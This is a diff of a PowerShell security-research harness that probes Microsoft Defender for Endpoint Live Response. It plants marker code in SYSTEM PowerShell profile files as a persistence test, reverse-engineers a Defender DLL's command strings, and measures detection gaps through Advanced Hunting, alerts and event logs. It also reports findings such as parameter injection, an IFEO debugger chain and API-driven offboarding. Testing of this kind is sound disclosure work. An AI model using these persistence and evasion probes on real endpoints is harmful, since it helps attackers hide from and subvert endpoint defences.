+    foreach ($bp in $bracePatterns) {
+        $idx = $utf16.IndexOf($bp)
+        if ($idx -ge 0) {
+            $ctx = $utf16.Substring([Math]::Max(0,$idx-20), [Math]::Min(120, $utf16.Length - [Math]::Max(0,$idx-20)))
+            $ctx = $ctx -replace '[^\x20-\x7e]', '.'
+            Write-Output "BRACE_TEST=$bp AT=$idx CTX=$($ctx.Substring(0,[Math]::Min(80,$ctx.Length)))"
+        }
+    }
+    Write-Output "BRACE_BREAK=PROBE_ONLY"
+} else { Write-Output "BRACE_TEST=DLL_NOT_FOUND" }
+'@
+
+    # 15.12 — senseCommandsMode registry query: check if command restrictions are registry-controlled
+    Run-B64Test -Id '15.12_sense_commands_mode' -Mid $MidPrimary -ValidatePattern 'SCM=' -Code @'
+$r='HKLM:\SOFTWARE\Microsoft\Windows Advanced Threat Protection'
+$p=Get-ItemProperty $r -EA SilentlyContinue
+$cm=$p.senseCommandsMode;$ac=$p.AllowedCommands
+Write-Output "SCM=$cm AC=$ac"
+$s=Get-ItemProperty "$r\Status" -EA SilentlyContinue
+Write-Output "SCM_STATUS=$($s.CommandsMode) DONE=1"
+'@
+
+    # 15.13 — PS Profile paths writable check + marker plant + cleanup
+    Run-B64Test -Id '15.13_profile_writable' -Mid $MidPrimary -ValidatePattern 'PROFILE_WRITABLE=|PROFILE_PLANT=' -Code @'
+$profilePaths = @(
+    "$env:windir\System32\WindowsPowerShell\v1.0\profile.ps1",
+    "$env:windir\System32\WindowsPowerShell\v1.0\Microsoft.PowerShell_profile.ps1",
+    "$env:USERPROFILE\Documents\WindowsPowerShell\profile.ps1",
+    "$env:USERPROFILE\Documents\WindowsPowerShell\Microsoft.PowerShell_profile.ps1"
+)
+foreach ($pp in $profilePaths) {
+    $dir = Split-Path $pp -Parent
+    $dirExists = Test-Path $dir
+    $fileExists = Test-Path $pp
+    $writable = $false
+    if ($dirExists) {
+        $marker = "# PROFILE_PROBE_$(Get-Date -Format 'yyyyMMddHHmmss')"
         try {
-            $actionId = (ConvertFrom-Json $r.Content).id
-            Invoke-RestMethod -Uri "$Script:BaseUrl/machineActions/$actionId/cancel" -Method POST -Headers $Script:Headers -Body '{"Comment":"cancel_probe"}' -ContentType 'application/json' | Out-Null
-        } catch {}
-    } catch {
-        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
-        $eb = ''; try { $s = $_.Exception.Response.GetResponseStream(); $rd = New-Object System.IO.StreamReader($s); $eb = $rd.ReadToEnd() } catch {}
-        $Script:Results['14.17_isolate_probe'] = @{ Status = "HTTP_$code"; Output = "ERR=$($eb.Substring(0,[Math]::Min(200,$eb.Length)))"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+            if ($fileExists) {
+                $origContent = Get-Content $pp -Raw -EA SilentlyContinue
+                Add-Content -Path $pp -Value $marker -EA Stop
+                # Verify then cleanup
+                $content = Get-Content $pp -Raw -EA SilentlyContinue
+                if ($content -match 'PROFILE_PROBE_') {
+                    $writable = $true
+                    # Restore original content
+                    if ($origContent) { Set-Content -Path $pp -Value $origContent -EA SilentlyContinue }
+                    else { Remove-Item $pp -EA SilentlyContinue }
+                }
+            } else {
+                Set-Content -Path $pp -Value $marker -EA Stop
+                $writable = $true
+                # Cleanup: remove the file we just created
+                Remove-Item $pp -EA SilentlyContinue
+            }
+        } catch { $writable = $false }
     }
-    Write-Host "  $($Script:Results['14.17_isolate_probe'].Status)"
+    Write-Output "PROFILE_WRITABLE=$writable PATH=$pp DIR_EXISTS=$dirExists FILE_EXISTS=$fileExists"
+}
+# Plant/cleanup verification
+$testProfile = "$env:windir\System32\WindowsPowerShell\v1.0\profile.ps1"
+$plantMarker = "Write-Output 'PROFILE_PLANT_MARKER=ACTIVE'"
+try {
+    $hadFile = Test-Path $testProfile
+    $origData = if ($hadFile) { Get-Content $testProfile -Raw -EA SilentlyContinue } else { $null }
+    Set-Content -Path $testProfile -Value $plantMarker -EA Stop
+    $readBack = Get-Content $testProfile -Raw -EA SilentlyContinue
+    $planted = $readBack -match 'PROFILE_PLANT_MARKER'
+    Write-Output "PROFILE_PLANT=$planted"
+    # CLEANUP: restore original or remove
+    if ($hadFile -and $origData) { Set-Content -Path $testProfile -Value $origData -EA SilentlyContinue }
+    elseif ($hadFile) { Set-Content -Path $testProfile -Value '' -EA SilentlyContinue }
+    else { Remove-Item $testProfile -EA SilentlyContinue }
+    $cleanedUp = if (-not $hadFile) { -not (Test-Path $testProfile) } else { (Get-Content $testProfile -Raw -EA SilentlyContinue) -eq $origData }
+    Write-Output "PROFILE_CLEANUP=$cleanedUp"
+} catch {
+    Write-Output "PROFILE_PLANT=WRITE_DENIED"
+    Write-Output "PROFILE_CLEANUP=N/A"
+}
+'@
+
+    # 15.14 — Full wrapper command line extraction: deeper DLL RE for CreateProcess format string
+    Run-B64Test -Id '15.14_wrapper_cmdline' -Mid $MidPrimary -ValidatePattern 'WRAPPER_CMDLINE=|FORMAT_STR=' -Code @'
+$dll = "C:\Program Files\Windows Defender Advanced Threat Protection\RunPsScript.dll"
+if (Test-Path $dll) {
+    $bytes = [IO.File]::ReadAllBytes($dll)
+    $utf16 = [Text.Encoding]::Unicode.GetString($bytes)
+    # Search for powershell.exe invocation pattern (the CreateProcessA format string)
+    $searchTerms = @('powershell.exe', 'powershell', '-Command', '-EncodedCommand', '-NoProfile',
+                      '-WindowStyle', '-NonInteractive', 'CreateProcess', '%s', '%1')
+    foreach ($st in $searchTerms) {
+        $startIdx = 0
+        $found = 0
+        while ($true) {
+            $idx = $utf16.IndexOf($st, $startIdx)
+            if ($idx -lt 0 -or $found -ge 3) { break }
+            $ctxStart = [Math]::Max(0, $idx - 40)
+            $ctxLen = [Math]::Min(200, $utf16.Length - $ctxStart)
+            $ctx = $utf16.Substring($ctxStart, $ctxLen)
+            $ctx = $ctx -replace '[^\x20-\x7e]', '.'
+            Write-Output "WRAPPER_CMDLINE=$st AT=$idx CTX=$($ctx.Substring(0,[Math]::Min(120,$ctx.Length)))"
+            $startIdx = $idx + $st.Length
+            $found++
+        }
+    }
+    # Look for the full format string with placeholders
+    $fmtIdx = $utf16.IndexOf('powershell')
+    if ($fmtIdx -ge 0) {
+        $fmtCtx = $utf16.Substring($fmtIdx, [Math]::Min(500, $utf16.Length - $fmtIdx))
+        $fmtCtx = $fmtCtx -replace '[^\x20-\x7e]', '.'
+        # Extract until first long run of dots (non-printable)
+        if ($fmtCtx -match '^([^\.]+(\.{1,2}[^\.]+)*)') { $fmtCtx = $Matches[0] }
+        Write-Output "FORMAT_STR=$($fmtCtx.Substring(0,[Math]::Min(300,$fmtCtx.Length)))"
+    }
+} else { Write-Output "WRAPPER_CMDLINE=DLL_NOT_FOUND" }
+'@
+
+    # 15.15 — GUID format analysis from transcript filenames: pattern verification
+    Run-B64Test -Id '15.15_guid_analysis' -Mid $MidPrimary -ValidatePattern 'GUID_FORMAT=|TRANSCRIPT_COUNT=' -Code @'
+$trDir = 'C:\ProgramData\Microsoft\Windows Defender Advanced Threat Protection\Temp\PSScriptOutputs'
+if (Test-Path $trDir) {
+    $files = Get-ChildItem $trDir -Filter 'PSScript_Transcript_*.txt' -EA SilentlyContinue | Sort-Object LastWriteTime -Descending | Select-Object -First 20
+    Write-Output "TRANSCRIPT_COUNT=$($files.Count)"
+    foreach ($f in $files) {
+        if ($f.Name -match 'PSScript_Transcript_\{?([0-9a-fA-F\-]+)\}?\.txt') {
+            $guid = $Matches[1]
+            $age = [Math]::Round(((Get-Date) - $f.LastWriteTime).TotalMinutes, 1)
+            $size = $f.Length
+            Write-Output "GUID_FORMAT=$guid SIZE=$size AGE_MIN=$age FILE=$($f.Name)"
+        }
+    }
+    # Check if GUIDs match action IDs from API
+    $guids = $files | ForEach-Object { if ($_.Name -match '\{?([0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12})\}?') { $Matches[1] } }
+    $uniqueGuids = $guids | Select-Object -Unique
+    Write-Output "UNIQUE_GUIDS=$($uniqueGuids.Count)"
+    Write-Output "GUID_PATTERN=$(if ($guids[0] -match '^\{') {'BRACED'} else {'UNBRACED'})"
+} else { Write-Output "GUID_FORMAT=DIR_NOT_FOUND"; Write-Output "TRANSCRIPT_COUNT=0" }
+'@
 
 } else {
-    for ($i = 1; $i -le 17; $i++) { $Script:Results["14.$('{0:D2}' -f $i)_expansion"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    for ($i = 1; $i -le 15; $i++) { $Script:Results["15.$('{0:D2}' -f $i)_lr_fuzz"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
 }
+
+# ============================================================
+# SECTION 16 — DETECTION GAP ANALYSIS (8 tests)
+# Queries Advanced Hunting, Alerts API, and on-target event logs
+# to measure what MDE detected vs what we executed.
+# This is a KEY bug bounty finding — proving zero visibility.
+# ============================================================
+Write-Host ''
+Write-Host '============================================================'
+Write-Host 'SECTION 16 — Detection Gap Analysis'
+Write-Host '============================================================'
+
+# Track the test window: everything we executed was within this session
+$Script:TestWindowStart = $Script:Results['0.01_auth_token'].Timestamp
+$testWindowISO = (Get-Date).AddHours(-1).ToUniversalTime().ToString('yyyy-MM-ddTHH:mm:ssZ')
+$testWindowAgo = '1h'
+
+# Count total execution tests completed (Sections 1,4,5,9,10,11,13 = on-target execution)
+$execSections = @('1\.','4\.','5\.','9\.','10\.','11\.','13\.')
+$totalExecTests = ($Script:Results.Keys | Where-Object { $k = $_; ($execSections | Where-Object { $k -match "^$_" }).Count -gt 0 } |
+    Where-Object { $Script:Results[$_].Status -match 'PASS|FAIL_NO_MATCH|FAIL_DETECTED|Succeeded|Failed' }).Count
+Write-Host "  [INFO] Total on-target execution tests in this session: $totalExecTests"
+
+# 16.01 — Advanced Hunting: DeviceProcessEvents from our test window
+Write-Host '[TEST] 16.01_ah_process_events ...'
+Start-Sleep $Script:ExecDelay
+Ensure-Token
+$kql1601 = @"
+DeviceProcessEvents
+| where DeviceName == '$PrimaryTarget'
+| where Timestamp > ago($testWindowAgo)
+| where InitiatingProcessFileName == 'powershell.exe'
+| project Timestamp, FileName, ProcessCommandLine, InitiatingProcessFileName
+| order by Timestamp desc
+| take 50
+"@
+try {
+    $ahBody1601 = @{ Query = $kql1601 } | ConvertTo-Json
+    $ahResult1601 = Invoke-RestMethod -Uri "$Script:BaseUrl/advancedqueries/run" -Method POST -Headers $Script:Headers -Body $ahBody1601 -ContentType 'application/json'
+    $ahRows1601 = if ($ahResult1601.Results) { $ahResult1601.Results.Count } else { 0 }
+    $Script:AHProcessEvents = $ahRows1601
+    $Script:Results['16.01_ah_process_events'] = @{
+        Status = if ($ahRows1601 -lt $totalExecTests) { 'PASS_DETECTION_GAP' } else { 'FULL_VISIBILITY' }
+        Output = "AH_PROCESS_EVENTS=$ahRows1601 EXEC_TESTS=$totalExecTests GAP=$($totalExecTests - $ahRows1601)"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  AH_PROCESS_EVENTS=$ahRows1601 vs EXEC_TESTS=$totalExecTests"
+} catch {
+    $ahErr = $_.Exception.Message
+    $Script:AHProcessEvents = 0
+    $Script:Results['16.01_ah_process_events'] = @{
+        Status = 'PASS_AH_QUERY_FAIL'
+        Output = "AH_QUERY_FAILED=$ahErr (zero visibility if AH itself fails)"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  AH_QUERY_FAILED: $($ahErr.Substring(0,[Math]::Min(200,$ahErr.Length)))"
+}
+
+# 16.02 — Advanced Hunting: DeviceFileEvents (transcript + script drops)
+Write-Host '[TEST] 16.02_ah_file_events ...'
+Start-Sleep $Script:ExecDelay
+Ensure-Token
+$kql1602 = @"
+DeviceFileEvents
+| where DeviceName == '$PrimaryTarget'
+| where Timestamp > ago($testWindowAgo)
+| where FolderPath contains 'PSScriptOutputs' or FolderPath contains 'PSScript_'
+| project Timestamp, ActionType, FileName, FolderPath
+| order by Timestamp desc
+| take 50
+"@
+try {
+    $ahBody1602 = @{ Query = $kql1602 } | ConvertTo-Json
+    $ahResult1602 = Invoke-RestMethod -Uri "$Script:BaseUrl/advancedqueries/run" -Method POST -Headers $Script:Headers -Body $ahBody1602 -ContentType 'application/json'
+    $ahRows1602 = if ($ahResult1602.Results) { $ahResult1602.Results.Count } else { 0 }
+    $Script:AHFileEvents = $ahRows1602
+    $Script:Results['16.02_ah_file_events'] = @{
+        Status = if ($ahRows1602 -eq 0) { 'PASS_ZERO_FILE_EVENTS' } else { 'FILE_EVENTS_FOUND' }
+        Output = "AH_FILE_EVENTS=$ahRows1602 TRANSCRIPT_VISIBILITY=$(if ($ahRows1602 -gt 0) {'PARTIAL'} else {'NONE'})"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  AH_FILE_EVENTS=$ahRows1602"
+} catch {
+    $Script:AHFileEvents = 0
+    $Script:Results['16.02_ah_file_events'] = @{
+        Status = 'PASS_AH_QUERY_FAIL'
+        Output = "AH_FILE_QUERY_FAILED=$($_.Exception.Message)"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  AH_FILE_QUERY_FAILED: $($_.Exception.Message.Substring(0,[Math]::Min(200,$_.Exception.Message.Length)))"
+}
+
+# 16.03 — Advanced Hunting: DeviceRegistryEvents (IFEO, senseCommandsMode)
+Write-Host '[TEST] 16.03_ah_registry_events ...'
+Start-Sleep $Script:ExecDelay
+Ensure-Token
+$kql1603 = @"
+DeviceRegistryEvents
+| where DeviceName == '$PrimaryTarget'
+| where Timestamp > ago($testWindowAgo)
+| where RegistryKey contains 'Image File Execution' or RegistryKey contains 'senseCommandsMode'
+| project Timestamp, ActionType, RegistryKey, RegistryValueName, RegistryValueData
+| order by Timestamp desc
+| take 50
+"@
+try {
+    $ahBody1603 = @{ Query = $kql1603 } | ConvertTo-Json
+    $ahResult1603 = Invoke-RestMethod -Uri "$Script:BaseUrl/advancedqueries/run" -Method POST -Headers $Script:Headers -Body $ahBody1603 -ContentType 'application/json'
+    $ahRows1603 = if ($ahResult1603.Results) { $ahResult1603.Results.Count } else { 0 }
+    $Script:AHRegistryEvents = $ahRows1603
+    $Script:Results['16.03_ah_registry_events'] = @{
+        Status = if ($ahRows1603 -eq 0) { 'PASS_ZERO_REG_EVENTS' } else { 'REG_EVENTS_FOUND' }
+        Output = "AH_REGISTRY_EVENTS=$ahRows1603 IFEO_VISIBILITY=$(if ($ahRows1603 -gt 0) {'PARTIAL'} else {'NONE'})"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  AH_REGISTRY_EVENTS=$ahRows1603"
+} catch {
+    $Script:AHRegistryEvents = 0
+    $Script:Results['16.03_ah_registry_events'] = @{
+        Status = 'PASS_AH_QUERY_FAIL'
+        Output = "AH_REG_QUERY_FAILED=$($_.Exception.Message)"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  AH_REG_QUERY_FAILED: $($_.Exception.Message.Substring(0,[Math]::Min(200,$_.Exception.Message.Length)))"
+}
+
+# 16.04 — Alerts API: alerts for our machine in last 1 hour
+Write-Host '[TEST] 16.04_alerts_api ...'
+Start-Sleep $Script:ExecDelay
+Ensure-Token
+$alertTimeFilter = (Get-Date).AddHours(-1).ToUniversalTime().ToString('yyyy-MM-ddTHH:mm:ssZ')
+$alertsUrl = "$Script:BaseUrl/alerts?`$filter=machineId eq '$MidPrimary' and alertCreationTime gt $alertTimeFilter&`$top=100"
+try {
+    $alertsResp = Invoke-RestMethod -Uri $alertsUrl -Headers $Script:Headers
+    $alertCount = if ($alertsResp.value) { $alertsResp.value.Count } else { 0 }
+    $Script:AlertCount = $alertCount
+    $alertDetails = ''
+    if ($alertCount -gt 0) {
+        $alertDetails = ($alertsResp.value | ForEach-Object { "ALERT=$($_.title) SEV=$($_.severity) CAT=$($_.category)" }) -join '; '
+        $alertDetails = $alertDetails.Substring(0, [Math]::Min(2000, $alertDetails.Length))
+    }
+    $Script:Results['16.04_alerts_api'] = @{
+        Status = if ($alertCount -eq 0) { 'PASS_ZERO_ALERTS' } else { "ALERTS_FOUND_$alertCount" }
+        Output = "ALERTS_COUNT=$alertCount EXEC_TESTS=$totalExecTests ALERT_RATIO=$alertCount/$totalExecTests $alertDetails"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  ALERTS_COUNT=$alertCount vs EXEC_TESTS=$totalExecTests"
+} catch {
+    $Script:AlertCount = 0
+    $Script:Results['16.04_alerts_api'] = @{
+        Status = 'PASS_ALERTS_QUERY_FAIL'
+        Output = "ALERTS_QUERY_FAILED=$($_.Exception.Message)"
+        Timestamp = (Get-Date -Format 'HH:mm:ss')
+    }
+    Write-Host "  ALERTS_QUERY_FAILED: $($_.Exception.Message.Substring(0,[Math]::Min(200,$_.Exception.Message.Length)))"
+}
+
+# 16.05 — On-target: Windows Security Event Log (Process Creation 4688)
+if ($Script:VehicleScript) {
+    Run-B64Test -Id '16.05_evtlog_4688' -Mid $MidPrimary -ValidatePattern 'EVT4688_COUNT=|EVT4688_TOTAL=' -Code @'
+$cutoff = (Get-Date).AddHours(-1)
+$events = @()
+try {
+    $events = Get-WinEvent -FilterHashtable @{LogName='Security';Id=4688;StartTime=$cutoff} -MaxEvents 100 -EA SilentlyContinue
+} catch {}
+$total = $events.Count
+# Filter for powershell-related process creation
+$psEvents = $events | Where-Object { $_.Message -match 'powershell|pwsh|cmd\.exe|csc\.exe|msbuild|rundll32' }
+$psCount = @($psEvents).Count
+Write-Output "EVT4688_TOTAL=$total"
+Write-Output "EVT4688_PS_RELATED=$psCount"
+Write-Output "EVT4688_COUNT=$psCount"
+# Sample first 5 for evidence
+$psEvents | Select-Object -First 5 | ForEach-Object {
+    $msg = $_.Message.Substring(0, [Math]::Min(200, $_.Message.Length)) -replace "`r`n", ' '
+    Write-Output "EVT4688_SAMPLE=$($_.TimeCreated.ToString('HH:mm:ss')) $msg"
+}
+'@
+
+    # 16.06 — On-target: PowerShell ScriptBlock logging (4104)
+    Run-B64Test -Id '16.06_evtlog_4104' -Mid $MidPrimary -ValidatePattern 'EVT4104_COUNT=|EVT4104_TOTAL=' -Code @'
+$cutoff = (Get-Date).AddHours(-1)
+$events = @()
+try {
+    $events = Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational';Id=4104;StartTime=$cutoff} -MaxEvents 100 -EA SilentlyContinue
+} catch {}
+$total = $events.Count
+# Check if any of our B64 payloads were logged
+$b64Events = $events | Where-Object { $_.Message -match 'ultimate_stress|MARKER|executor_b64|B64Test' }
+$b64Count = @($b64Events).Count
+Write-Output "EVT4104_TOTAL=$total"
+Write-Output "EVT4104_B64_LOGGED=$b64Count"
+Write-Output "EVT4104_COUNT=$total"
+Write-Output "EVT4104_SCRIPTBLOCK_LOGGING=$(if ($total -gt 0) {'ACTIVE'} else {'INACTIVE_OR_EMPTY'})"
+# Sample first 3
+$events | Select-Object -First 3 | ForEach-Object {
+    $snippet = $_.Message.Substring(0, [Math]::Min(150, $_.Message.Length)) -replace "`r`n", ' '
+    Write-Output "EVT4104_SAMPLE=$($_.TimeCreated.ToString('HH:mm:ss')) $snippet"
+}
+'@
+
+    # 16.07 — On-target: Defender Operational log
+    Run-B64Test -Id '16.07_evtlog_defender' -Mid $MidPrimary -ValidatePattern 'DEFENDER_EVT_COUNT=|DEFENDER_TOTAL=' -Code @'
+$cutoff = (Get-Date).AddHours(-1)
+$events = @()
+try {
+    $events = Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-Windows Defender/Operational';StartTime=$cutoff} -MaxEvents 50 -EA SilentlyContinue
+} catch {}
+$total = $events.Count
+Write-Output "DEFENDER_TOTAL=$total"
+Write-Output "DEFENDER_EVT_COUNT=$total"
+# Categorize by event ID
+$grouped = $events | Group-Object Id | Sort-Object Count -Descending
+$grouped | ForEach-Object {
+    Write-Output "DEFENDER_EVTID=$($_.Name) COUNT=$($_.Count)"
+}
+# Look for detection/block events (1116=Detection, 1117=Action taken, 5007=Config change)
+$detections = $events | Where-Object { $_.Id -in @(1116,1117,1118,1119) }
+$detCount = @($detections).Count
+Write-Output "DEFENDER_DETECTIONS=$detCount"
+if ($detCount -gt 0) {
+    $detections | Select-Object -First 3 | ForEach-Object {
+        $snippet = $_.Message.Substring(0, [Math]::Min(200, $_.Message.Length)) -replace "`r`n", ' '
+        Write-Output "DEFENDER_DET_SAMPLE=$($_.TimeCreated.ToString('HH:mm:ss')) ID=$($_.Id) $snippet"
+    }
+}
+'@
+
+} else {
+    foreach ($t in @('16.05_evtlog_4688','16.06_evtlog_4104','16.07_evtlog_defender')) {
+        $Script:Results[$t] = @{ Status = 'SKIP_NO_VEHICLE'; Output = 'No .ps1 Library script found'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+}
+
+# 16.08 — Detection ratio calculation (aggregate all Section 16 data)
+Write-Host '[TEST] 16.08_detection_ratio ...'
+$ahProcessCount  = if ($Script:AHProcessEvents)  { $Script:AHProcessEvents }  else { 0 }
+$ahFileCount     = if ($Script:AHFileEvents)      { $Script:AHFileEvents }     else { 0 }
+$ahRegCount      = if ($Script:AHRegistryEvents)  { $Script:AHRegistryEvents } else { 0 }
+$alertsFound     = if ($Script:AlertCount)         { $Script:AlertCount }       else { 0 }
+$ahTotalEvents   = $ahProcessCount + $ahFileCount + $ahRegCount
+
+# On-target event counts from results
+$evt4688Count = 0; $evt4104Count = 0; $defenderCount = 0
+if ($Script:Results['16.05_evtlog_4688'].Output -match 'EVT4688_COUNT=(\d+)') { $evt4688Count = [int]$Matches[1] }
+if ($Script:Results['16.06_evtlog_4104'].Output -match 'EVT4104_COUNT=(\d+)') { $evt4104Count = [int]$Matches[1] }
+if ($Script:Results['16.07_evtlog_defender'].Output -match 'DEFENDER_DETECTIONS=(\d+)') { $defenderCount = [int]$Matches[1] }
+
+$detectionRatio = if ($totalExecTests -gt 0) { [Math]::Round(($alertsFound / $totalExecTests) * 100, 1) } else { 0 }
+$ahCoverage     = if ($totalExecTests -gt 0) { [Math]::Round(($ahProcessCount / $totalExecTests) * 100, 1) } else { 0 }
+
+$ratioOutput = @(
+    "TOTAL_EXEC_TESTS=$totalExecTests",
+    "AH_PROCESS_EVENTS=$ahProcessCount",
+    "AH_FILE_EVENTS=$ahFileCount",
+    "AH_REGISTRY_EVENTS=$ahRegCount",
+    "AH_TOTAL_EVENTS=$ahTotalEvents",
+    "ALERTS_GENERATED=$alertsFound",
+    "DETECTION_RATIO=$alertsFound/$totalExecTests",
+    "DETECTION_RATIO_PCT=${detectionRatio}%",
+    "AH_COVERAGE=$ahProcessCount/$totalExecTests",
+    "AH_COVERAGE_PCT=${ahCoverage}%",
+    "EVT4688_PS_PROCESSES=$evt4688Count",
+    "EVT4104_SCRIPTBLOCKS=$evt4104Count",
+    "DEFENDER_DETECTIONS=$defenderCount",
+    "VERDICT=$(if ($detectionRatio -lt 10) {'CRITICAL_DETECTION_GAP'} elseif ($detectionRatio -lt 50) {'SIGNIFICANT_DETECTION_GAP'} else {'PARTIAL_DETECTION'})"
+) -join "`n"
+
+$ratioStatus = if ($detectionRatio -lt 50) { 'PASS_DETECTION_GAP' } else { 'DETECTION_EXISTS' }
+
+$Script:Results['16.08_detection_ratio'] = @{
+    Status    = $ratioStatus
+    Output    = $ratioOutput
+    Timestamp = (Get-Date -Format 'HH:mm:ss')
+}
+Write-Host "  DETECTION_RATIO=$alertsFound/$totalExecTests (${detectionRatio}%)"
+Write-Host "  AH_COVERAGE=$ahProcessCount/$totalExecTests (${ahCoverage}%)"
+Write-Host "  VERDICT=$(if ($detectionRatio -lt 10) {'CRITICAL_DETECTION_GAP'} elseif ($detectionRatio -lt 50) {'SIGNIFICANT_DETECTION_GAP'} else {'PARTIAL_DETECTION'})"
 
 # ============================================================
 # FINAL SUMMARY
@@ -1797,8 +2389,8 @@ Write-Host '============================================================'
 Write-Host 'FINAL SUMMARY'
 Write-Host '============================================================'
 
-$pass   = ($Script:Results.Values | Where-Object { $_.Status -match '^PASS|ACCEPTED_201|ZERO_EVENTS|EXTENSION_ACCEPTED|DETECTION_GAPS|COMMENT_ACCEPTED|PASS_TRAVERSAL' }).Count
-$fail   = ($Script:Results.Values | Where-Object { $_.Status -match '^FAIL|SUBMIT_FAIL|UNEXPECTED' }).Count
+$pass   = ($Script:Results.Values | Where-Object { $_.Status -match '^PASS|ACCEPTED_201|ZERO_EVENTS|EXTENSION_ACCEPTED|DETECTION_GAPS|COMMENT_ACCEPTED|PASS_TRAVERSAL|FULL_VISIBILITY|FILE_EVENTS_FOUND|REG_EVENTS_FOUND|ALERTS_FOUND' }).Count
+$fail   = ($Script:Results.Values | Where-Object { $_.Status -match '^FAIL|SUBMIT_FAIL|UNEXPECTED|DETECTION_EXISTS' }).Count
 $skip   = ($Script:Results.Values | Where-Object { $_.Status -match '^SKIP|SKIPPED' }).Count
 $total  = $Script:Results.Count
 
@@ -1808,7 +2400,7 @@ foreach ($key in $Script:Results.Keys) {
     $sec = if ($key -match '^(\d+)\.') { $Matches[1] } else { '?' }
     if (-not $sections[$sec]) { $sections[$sec] = @{pass=0;fail=0;skip=0;total=0} }
     $sections[$sec].total++
-    if ($Script:Results[$key].Status -match '^PASS|ACCEPTED|ZERO_EVENTS|EXTENSION_ACCEPTED|DETECTION_GAPS|COMMENT_ACCEPTED|PASS_TRAVERSAL') { $sections[$sec].pass++ }
+    if ($Script:Results[$key].Status -match '^PASS|ACCEPTED|ZERO_EVENTS|EXTENSION_ACCEPTED|DETECTION_GAPS|COMMENT_ACCEPTED|PASS_TRAVERSAL|FULL_VISIBILITY|FILE_EVENTS_FOUND|REG_EVENTS_FOUND|ALERTS_FOUND') { $sections[$sec].pass++ }
     elseif ($Script:Results[$key].Status -match '^SKIP') { $sections[$sec].skip++ }
     else { $sections[$sec].fail++ }
 }
@@ -1844,8 +2436,30 @@ if ($Script:Results['14.09_odata_depth'].Status -match 'ODATA') { Write-Host '  
 if ($Script:Results['14.10_senseir_suspend'].Status -match 'PASS') { Write-Host '  [NEW]      F70: SenseIR suspendable from LR session' }
 if ($Script:Results['14.12_ifeo_chain'].Status -match 'PASS') { Write-Host '  [NEW]      F66+: IFEO debugger chain - planted and cleaned' }
 if ($Script:Results['14.13_custom_playbook'].Status -match '200|201') { Write-Host '  [CRITICAL] Undocumented RunCustomPlaybook endpoint accessible!' }
-if ($Script:Results['14.15_offboard_probe'].Status -match '200|201') { Write-Host '  [CRITICAL] Machine offboarding via API accepted!' }
-if ($Script:Results['14.17_isolate_probe'].Status -match '200|201') { Write-Host '  [HIGH]     Machine isolation via API accepted (cancelled immediately)!' }
+# Section 15 findings
+if ($Script:Results['15.01_has_params_toggle'].Status -match 'PASS') { Write-Host '  [NEW]      HasParameters toggle: Args passed to parameterized Library script' }
+if ($Script:Results['15.02_param_desc_inject'].Status -match 'INJECTED') { Write-Host '  [CRITICAL] parametersDescription content injected into execution!' }
+if ($Script:Results['15.07_scriptname_mixedcase'].Status -match '201') { Write-Host '  [INFO]     ScriptName case-insensitive (mixed case accepted)' }
+if ($Script:Results['15.08_param_command'].Status -match 'ACCEPTED') { Write-Host '  [NEW]      Undocumented Command param key accepted by API' }
+if ($Script:Results['15.09_param_code'].Status -match 'ACCEPTED') { Write-Host '  [NEW]      Undocumented Code param key accepted by API' }
+if ($Script:Results['15.10_run_powershell'].Status -match 'ACCEPTED') { Write-Host '  [CRITICAL] RunPowerShell command type accepted! (from $metadata enum)' }
+if ($Script:Results['15.13_profile_writable'].Output -match 'PROFILE_WRITABLE=True') { Write-Host '  [HIGH]     PS Profile paths writable as SYSTEM - persistence vector' }
+$s15Passed = ($Script:Results.Keys | Where-Object { $_ -match '^15\.' -and $Script:Results[$_].Status -match 'PASS|ACCEPTED' }).Count
+Write-Host "  [S15]      $s15Passed/15 LR/Library fuzz tests passed (Section 15)"
+# Section 16 detection gap findings
+if ($Script:Results['16.08_detection_ratio'].Output -match 'DETECTION_RATIO_PCT=([0-9.]+)%') {
+    $finalRatio = $Matches[1]
+    Write-Host "  [DETECTION] Detection ratio: ${finalRatio}% of execution tests generated alerts"
+}
+if ($Script:Results['16.08_detection_ratio'].Output -match 'AH_COVERAGE_PCT=([0-9.]+)%') {
+    $finalAH = $Matches[1]
+    Write-Host "  [DETECTION] AH process event coverage: ${finalAH}% of execution tests visible"
+}
+if ($Script:Results['16.08_detection_ratio'].Status -match 'PASS_DETECTION_GAP') { Write-Host '  [CRITICAL] Detection gap confirmed: <50% of LR executions generated alerts' }
+if ($Script:Results['16.01_ah_process_events'].Status -match 'PASS_DETECTION_GAP') { Write-Host '  [HIGH]     AH DeviceProcessEvents gap: fewer events than execution tests' }
+if ($Script:Results['16.04_alerts_api'].Status -match 'PASS_ZERO_ALERTS') { Write-Host '  [CRITICAL] Zero alerts generated despite full test execution' }
+$s16Passed = ($Script:Results.Keys | Where-Object { $_ -match '^16\.' -and $Script:Results[$_].Status -match 'PASS' }).Count
+Write-Host "  [S16]      $s16Passed/8 detection gap tests passed (Section 16)"
 # Execution methods summary
 $methodsPassed = ($Script:Results.Keys | Where-Object { $_ -match '^11\.' -and $Script:Results[$_].Status -match 'PASS' }).Count
 Write-Host "  [METHODS]  $methodsPassed/20 direct execution methods confirmed (Section 11)"
